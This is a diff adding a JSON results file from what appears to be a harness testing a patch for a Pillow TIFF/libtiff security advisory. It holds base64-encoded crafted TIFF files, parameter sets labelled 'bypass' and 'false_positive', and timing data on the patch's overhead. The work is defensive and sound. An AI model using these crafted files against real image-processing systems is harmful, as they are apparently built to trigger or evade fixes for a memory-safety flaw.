+   "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBCAABAAAA//8AABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAAlAAAAEQBBAABAAAAhgAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+   "SUkqAAgAAAALAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBCAABAAAA//8AABUBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAEAAEQBBAABAAAAkgAAAEUBBAABAAAAlAAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+   "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBAgACAAAAYQAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAAlAAAAEQBBAABAAAAhgAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+   "SUkqAAgAAAAJAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBCAABAAAA//8AABUBAwABAAAAAQAAABYBAwABAAAAAAEAAEQBBAABAAAAegAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+   "SUkqAAgAAAALAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBAgACAAAAYQAAABUBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAEAAEQBBAABAAAAkgAAAEUBBAABAAAAlAAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+   "SUkqAAgAAAAJAAABAwABAAAAAAIAAAEBAwABAAAAAAEAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAAAAAAABEBBAACAAAAegAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAABQAAAAAAAACCAAAA8P//D///ABAB",
+   "SUkqAAgAAAAJAAABAwABAAAAAAIAAAEBAwABAAAAAAEAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAAAAAAABEBCQACAAAAegAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAABQAAAAAAAACCAAAA////////ABAB",
+   "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAAAAAAABUBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAEAAEQBBAACAAAAhgAAAEUBBAABAAAABAAAAAAAAACOAAAA8P//D/8AEAE=",
+   "SUkqAAgAAAAKAAABAwABAAAAAAIAAAEBAwABAAAAAAEAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAABAAAAAYBAwABAAAAAAAAABEBBAABAAAAhgAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAABQAAAAAAAAD//wAQAQ=="
+  ],
+  "false_positive": [
+   {
+    "compression": "jpeg",
+    "width": 256,
+    "height": 256,
+    "data_rows": 256,
+    "fill": 200
+   },
+   {
+    "compression": "jpeg",
+    "width": 128,
+    "height": 64,
+    "rows_per_strip": 16,
+    "data_rows": 500,
+    "fill": 10
+   },
+   {
+    "compression": "jpeg",
+    "layout": "tile",
+    "width": 256,
+    "height": 256,
+    "tile_width": 128,
+    "tile_height": 128,
+    "data_rows": 128,
+    "fill": 90
+   },
+   {
+    "compression": "jpeg",
+    "width": 100,
+    "height": 70,
+    "rows_per_strip": 32,
+    "fill": 44
+   },
+   {
+    "compression": "jpeg",
+    "layout": "tile",
+    "width": 300,
+    "height": 100,
+    "tile_width": 128,
+    "tile_height": 64,
+    "fill": 250
+   },
+   {
+    "compression": "jpeg",
+    "width": 64,
+    "height": 16,
+    "rows_per_strip": 1,
+    "fill": 128
+   },
+   {
+    "compression": "deflate",
+    "width": 200,
+    "height": 90,
+    "rows_per_strip": 8,
+    "pattern": "gradient"
+   },
+   {
+    "compression": "packbits",
+    "mode": "RGB",
+    "layout": "tile",
+    "width": 48,
+    "height": 40,
+    "tile_width": 32,
+    "tile_height": 32,
+    "pattern": "gradient"
+   },
+   {
+    "compression": "adobe_deflate",
+    "predictor": 2,
+    "mode": "RGB",
+    "width": 77,
+    "height": 33,
+    "pattern": "gradient"
+   },
+   {
+    "compression": "deflate",
+    "width": 1,
+    "height": 300,
+    "fill": 17
+   },
+   {
+    "compression": "jpeg",
+    "width": 500,
+    "height": 1,
+    "fill": 0
+   },
+   {
+    "compression": "packbits",
+    "width": 40,
+    "height": 40,
+    "rows_per_strip": 10,
+    "data_rows": 10,
+    "pattern": "gradient"
+   },
+   "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAACAAAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAhgAAABUBAwABAAAAAQAAABUBAwABAAAAAQAAABYBAwABAAAACAAAABcBBAABAAAAlAAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+   "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAACAAAAAIBAwABAAAACAAAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAhgAAABUBAwABAAAAAQAAABYBAwABAAAACAAAABcBBAABAAAAlAAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z"
+  ]
+ },
+ "perf": {
+  "original_ns": 3767833,
+  "patched_ns": 4031594,
+  "overhead_ns": 263761,
+  "overhead_pct": 7.0
+ },
+ "attempts_on_final": 0,
+ "samples": {
+  "bypass": [
+   {
+    "compression": "jpeg",
+    "width": 256,
+    "height": 256,
+    "data_rows": 1,
+    "fill": 10
+   },
+   {
+    "compression": "jpeg",
+    "width": 320,
+    "height": 256,
+    "rows_per_strip": 64,
+    "data_rows": 8,
+    "fill": 150
+   },
+   {
+    "compression": "jpeg",
+    "layout": "tile",
+    "width": 512,
+    "height": 512,
+    "tile_width": 256,
+    "tile_height": 256,
+    "data_rows": 16,
+    "fill": 77
+   },
+   {
+    "compression": "jpeg",
+    "layout": "tile",
+    "width": 64,
+    "height": 512,
+    "tile_width": 64,
+    "tile_height": 512,
+    "data_rows": 8,
+    "fill": 0
+   },
+   {
+    "compression": "jpeg",
+    "layout": "tile",
+    "width": 200,
+    "height": 150,
+    "tile_width": 256,
+    "tile_height": 256,
+    "data_rows": 24,
+    "fill": 255
+   },
+   {
+    "compression": "jpeg",
+    "width": 256,
+    "height": 256,
+    "data_rows": 248,
+    "fill": 120
+   },
+   {
+    "compression": "jpeg",
+    "width": 2048,
+    "height": 64,
+    "data_rows": 8,
+    "fill": 33
+   },
+   {
+    "compression": "jpeg",
+    "width": 173,
+    "height": 301,
+    "rows_per_strip": 301,
+    "data_rows": 3,
+    "fill": 90
+   },
+   {
+    "compression": "jpeg",
+    "layout": "tile",
+    "width": 96,
+    "height": 96,
+    "tile_width": 32,
+    "tile_height": 32,
+    "data_rows": 1,
+    "fill": 180
+   },
+   {
+    "compression": "jpeg",
+    "width": 64,
+    "height": 2048,
+    "rows_per_strip": 1024,
+    "data_rows": 100,
+    "fill": 5
+   },
+   {
+    "compression": "jpeg",
+    "layout": "tile",
+    "width": 1024,
+    "height": 64,
+    "tile_width": 1024,
+    "tile_height": 64,
+    "data_rows": 2,
+    "fill": 222
+   },
+   {
+    "compression": "jpeg",
+    "width": 128,
+    "height": 300,
+    "rows_per_strip": 128,
+    "data_rows": 32,
+    "fill": 60
+   }
+  ],
+  "false_positive": [
+   {
+    "compression": "jpeg",
+    "width": 256,
+    "height": 256,
+    "data_rows": 256,
+    "fill": 200
+   },
+   {
+    "compression": "jpeg",
+    "width": 128,
+    "height": 64,
+    "rows_per_strip": 16,
+    "data_rows": 500,
+    "fill": 10
+   },
+   {
+    "compression": "jpeg",
+    "layout": "tile",
+    "width": 256,
+    "height": 256,
+    "tile_width": 128,
+    "tile_height": 128,
+    "data_rows": 128,
+    "fill": 90
+   },
+   {
+    "compression": "jpeg",
+    "width": 100,
+    "height": 70,
+    "rows_per_strip": 32,
+    "fill": 44
+   },
+   {
+    "compression": "jpeg",
+    "layout": "tile",
+    "width": 300,
+    "height": 100,
+    "tile_width": 128,
+    "tile_height": 64,
+    "fill": 250
+   },
+   {
+    "compression": "jpeg",
+    "width": 64,
+    "height": 16,
+    "rows_per_strip": 1,
+    "fill": 128
+   },
+   {
+    "compression": "deflate",
+    "width": 200,
+    "height": 90,
+    "rows_per_strip": 8,
+    "pattern": "gradient"
+   },
+   {
+    "compression": "packbits",
+    "mode": "RGB",
+    "layout": "tile",
+    "width": 48,
+    "height": 40,
+    "tile_width": 32,
+    "tile_height": 32,
+    "pattern": "gradient"
+   },
+   {
+    "compression": "adobe_deflate",
+    "predictor": 2,
+    "mode": "RGB",
+    "width": 77,
+    "height": 33,
+    "pattern": "gradient"
+   },
+   {
+    "compression": "deflate",
+    "width": 1,
+    "height": 300,
+    "fill": 17
+   },
+   {
+    "compression": "jpeg",
+    "width": 500,
+    "height": 1,
+    "fill": 0
+   },
+   {
+    "compression": "packbits",
+    "width": 40,
+    "height": 40,
+    "rows_per_strip": 10,
+    "data_rows": 10,
+    "pattern": "gradient"
+   }
+  ]
+ },
+ "evidence": 36,
+ "exam": null,
+ "reason": "rounds",
+ "conflicts": [],
+ "case": "pillow-ghsa-462x-pgg6-55fp",
+ "target": "PIL.TiffImagePlugin:TiffImageFile._load_libtiff"
+}
